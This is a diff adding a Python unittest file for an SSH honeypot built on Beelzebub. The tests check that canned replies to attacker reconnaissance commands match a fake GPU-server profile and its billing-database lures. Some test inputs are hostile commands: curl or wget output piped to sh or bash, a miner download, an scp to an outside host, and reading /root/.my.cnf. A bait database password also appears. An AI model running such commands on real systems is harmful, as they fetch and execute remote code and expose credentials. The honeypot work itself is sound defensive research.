@@ -1,0 +1,201 @@
+"""Checks the generated fake-machine assets agree with config/machine.json.
+
+    python3 -m unittest discover -s scripts -p 'test_*.py'
+"""
+import json
+import re
+import unittest
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+M = json.loads((ROOT / "config/machine.json").read_text())
+
+RECON = ROOT / "config/beelzebub/ssh-recon.yaml"
+
+
+def entries():
+    """(regex, handler) pairs in file order, JSON-unescaped."""
+    txt = RECON.read_text()
+    out = []
+    for m in re.finditer(r'^  - regex: ("(?:[^"\\]|\\.)*")\n    handler: ("(?:[^"\\]|\\.)*")$', txt, re.M):
+        out.append((json.loads(m.group(1)), json.loads(m.group(2))))
+    return out
+
+
+def answer(cmd):
+    """First matching handler with {{mN}} groups filled, the same first-match
+    rule Beelzebub uses (other slots like {{ip}} stay as written)."""
+    for rx, out in entries():
+        mm = re.match(rx, cmd)
+        if mm:
+            for i, g in enumerate(mm.groups(), 1):
+                if g is None:
+                    continue
+                out = out.replace("{{m%d}}" % i, g)
+                base = g.rstrip("/").rsplit("/", 1)[-1] or "index.html"
+                out = out.replace("{{m%d_base}}" % i, base)
+            return out, mm
+    return None, None
+
+
+class TestRecon(unittest.TestCase):
+    def test_every_regex_compiles(self):
+        for rx, _ in entries():
+            re.compile(rx)
+
+    def test_known_slots_only(self):
+        ok = re.compile(r"^(ip|port|user|tty|now|now_nz|now_hms|login_hm|login_date|login_w|login_long|"
+                        r"up_sec|up_idle|up_dh|load1|load5|load15|sleep|m[1-9]|m[1-9]_base|up_sec_x\d+|"
+                        r"procs|procs_e|procs_ef|procs_top)(:\d+)?$")
+        for rx, out in entries():
+            for slot in re.findall(r"\{\{([^{}]+)\}\}", out):
+                name = slot.split(":", 1)[0]
+                if name == "sleep":
+                    continue
+                self.assertTrue(ok.match(slot), f"unknown slot {slot} in {rx[:40]}")
+
+    def test_identity_commands(self):
+        out, _ = answer("uname -a")
+        self.assertIn(M["kernel"]["release"], out)
+        self.assertIn(M["hostname"], out)
+        for cmd, want in [("nproc", str(M["cpu"]["sockets"] * M["cpu"]["cores_per_socket"] * M["cpu"]["threads_per_core"])),
+                          ("hostname", M["hostname"]),
+                          ("hostname -I", M["net"]["public_ip"]),
+                          ("systemd-detect-virt", "none"),
+                          ("cat /sys/class/dmi/id/product_name", M["dmi"]["product_name"])]:
+            out, _ = answer(cmd)
+            self.assertIsNotNone(out, cmd)
+            self.assertIn(want, out, cmd)
+
+    def test_cpuinfo_counts(self):
+        out, _ = answer("cat /proc/cpuinfo")
+        self.assertEqual(out.count("processor\t:"), 64)
+        self.assertEqual(out.count("physical id\t: 0"), 32)
+        self.assertEqual(out.count("physical id\t: 1"), 32)
+        out, _ = answer("cat /proc/cpuinfo | grep -c processor")
+        self.assertEqual(out, "64")
+        out, _ = answer("lscpu")
+        self.assertIn("CPU(s):                  64", out)
+        self.assertIn("Socket(s):           2", out)
+
+    def test_memory_consistent(self):
+        out, _ = answer("cat /proc/meminfo")
+        self.assertIn(f"MemTotal:       {M['memory']['total_kb']} kB", out)
+        out, _ = answer("free -m")
+        self.assertIn(str(M["memory"]["total_kb"] // 1024), out)
+
+    def test_gpus(self):
+        out, _ = answer("nvidia-smi")
+        self.assertEqual(out.count("A100-SXM4-80GB"), 2)
+        self.assertIn(M["nvidia_driver"], out)
+        out, _ = answer("nvidia-smi -L")
+        self.assertIn(M["gpus"][0]["uuid"], out)
+
+    def test_ps_lists_the_daemons(self):
+        out, _ = answer("ps aux")
+        for daemon in ["dockerd", "nvidia-persistenced", "ollama", "qdrant", "postgres", "nginx", "node_exporter"]:
+            self.assertIn(daemon, out)
+        self.assertIn("{{tty}}", out)  # the attacker's own shell shows up
+        out, _ = answer("ps aux | grep -v root")
+        self.assertNotIn("[kthreadd]", out)
+        self.assertIn("postgres", out)
+
+    def test_who_carries_the_client(self):
+        for cmd in ["w", "who", "env", "echo $SSH_CLIENT", "last"]:
+            out, _ = answer(cmd)
+            self.assertIsNotNone(out, cmd)
+            self.assertIn("{{ip}}", out, cmd)
+
+    def test_uptime_ticks(self):
+        out, _ = answer("cat /proc/uptime")
+        self.assertIn("{{up_sec}} {{up_sec_x62}}", out)
+        out, _ = answer("uptime")
+        self.assertIn("{{up_dh}}", out)
+
+    def test_network(self):
+        out, _ = answer("ip a")
+        self.assertIn(M["net"]["public_ip"], out)
+        self.assertIn(M["net"]["lan_ip"], out)
+        out, _ = answer("ip route")
+        self.assertIn("10.20.0.0/16", out)
+        self.assertNotIn("0.0.0.0/16", out)
+
+    def test_public_ip_services(self):
+        for cmd in ["curl ipinfo.io/ip", "curl ifconfig.me", "curl -s api.ipify.org",
+                    "wget -qO- icanhazip.com", "dig +short myip.opendns.com @resolver1.opendns.com"]:
+            out, _ = answer(cmd)
+            self.assertIsNotNone(out, cmd)
+            self.assertIn(M["net"]["public_ip"], out, cmd)
+        out, _ = answer("curl ipinfo.io/org")
+        self.assertIn(M["net"]["isp_as"], out)
+        out, _ = answer("curl ipinfo.io")
+        self.assertIn(M["net"]["city"], out)
+
+    def test_pipes_to_shell_say_nothing(self):
+        for cmd in ["curl http://1.2.3.4/x.sh | sh", "wget -q http://a.b/c | bash",
+                    "curl ipinfo.io | sh"]:
+            out, _ = answer(cmd)
+            self.assertIsNotNone(out, cmd)
+            self.assertEqual(out, "{{sleep:2}}", cmd)
+
+    def test_downloads_report_success(self):
+        out, _ = answer("wget http://speed.hetzner.de/100MB.bin")
+        self.assertIn("saved", out)
+        out, _ = answer("wget http://198.51.100.7/miner")
+        self.assertIn("saved", out)
+        self.assertIn("miner", out)
+        out, _ = answer("curl http://198.51.100.7/x")
+        self.assertIn("% Total", out)
+
+    def test_outbound_hangs(self):
+        out, _ = answer("ssh admin@10.9.9.9")
+        self.assertIn("timed out", out)
+        out, _ = answer("scp x root@1.2.3.4:/tmp/")
+        self.assertIn("{{sleep:", out)
+
+    def test_docker_ps_matches_lure(self):
+        out, _ = answer("docker ps")
+        for name in ["billing-db", "billing-api", "nginx", "postgres:15"]:
+            self.assertIn(name, out)
+
+    def test_billing_bait_survives(self):
+        out, _ = answer("mysql -u root -N -e 'show databases;'")
+        self.assertIn("billing", out)
+        out, _ = answer("cat /root/.my.cnf")
+        self.assertIn("Bk0ff1ce!Maria22", out)
+
+    def test_every_handler_has_a_regex(self):
+        txt = RECON.read_text()
+        self.assertIn("# BEGIN ATLAS-ICE RECON", txt)
+        self.assertIn("# END ATLAS-ICE RECON", txt)
+        self.assertGreater(len(entries()), 100)
+
+
+class TestGenGo(unittest.TestCase):
+    def test_constants_match_profile(self):
+        go = (ROOT / "lures/machine_gen.go").read_text()
+        for name, want in [("MachineHostname", M["hostname"]), ("MachineOS", M["os"]["pretty"]),
+                           ("MachineKernel", M["kernel"]["release"]), ("MachineCPU", M["cpu"]["model_name"]),
+                           ("MachinePublicIP", M["net"]["public_ip"]), ("MachineLANIP", M["net"]["lan_ip"]),
+                           ("MachineDriver", M["nvidia_driver"])]:
+            self.assertRegex(go, rf'{name}\s*=\s*"{re.escape(want)}"')
+        ncpu = M["cpu"]["sockets"] * M["cpu"]["cores_per_socket"] * M["cpu"]["threads_per_core"]
+        self.assertRegex(go, rf"MachineNCPU\s*=\s*{ncpu}")
+        self.assertRegex(go, rf"MachineMemKB\s*=\s*{M['memory']['total_kb']}")
+
+
+class TestFacts(unittest.TestCase):
+    def test_facts_cover_the_profile(self):
+        facts = (ROOT / "config/beelzebub/ssh-facts.txt").read_text()
+        for want in [M["dmi"]["sys_vendor"], M["cpu"]["model_name"], M["net"]["public_ip"],
+                     "A100-SXM4-80GB", str(M["boot_age_seconds"]), "10.20.0.0/16"]:
+            self.assertIn(want, facts)
+
+    def test_facts_embedded_in_prompt(self):
+        ai = (ROOT / "config/beelzebub/ssh-ai.yaml").read_text()
+        self.assertIn(M["cpu"]["model_name"], ai)
+        self.assertNotIn("KVM virtual machine", ai)
+
+
+if __name__ == "__main__":
+    unittest.main()
